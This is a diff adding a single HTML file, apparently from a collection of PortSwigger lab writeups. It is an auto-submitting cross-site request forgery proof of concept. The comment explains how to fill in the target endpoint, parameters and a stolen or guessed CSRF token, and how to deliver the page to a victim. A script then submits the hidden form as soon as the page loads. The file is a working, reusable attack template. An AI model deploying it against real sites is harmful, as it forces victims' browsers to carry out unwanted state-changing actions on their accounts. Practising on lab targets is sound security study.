@@ -1,0 +1,26 @@
+<!--
+  Auto-submitting CSRF PoC form.
+
+  Usage:
+    - Set TARGET_URL to the vulnerable endpoint.
+    - Add one <input type="hidden"> per parameter the real request needs.
+    - Set method="POST" or method="GET" to match whatever method the
+      target's validation gap requires (see writeups/csrf/02-token-depends-on-method.md
+      for why this sometimes matters).
+    - If the endpoint also validates a CSRF token you've been able to steal or
+      guess, add it here as a hidden input too.
+
+  Delivery: paste this into the PortSwigger exploit server's Body field
+  (or host it anywhere reachable by the victim), Store, then Deliver to victim.
+-->
+<html>
+  <body>
+    <form id="csrf-form" action="https://TARGET_URL/change-endpoint" method="POST">
+      <input type="hidden" name="param1" value="attacker-controlled-value" />
+      <!-- <input type="hidden" name="csrf" value="STOLEN-OR-GUESSED-TOKEN" /> -->
+    </form>
+    <script>
+      document.getElementById('csrf-form').submit();
+    </script>
+  </body>
+</html>
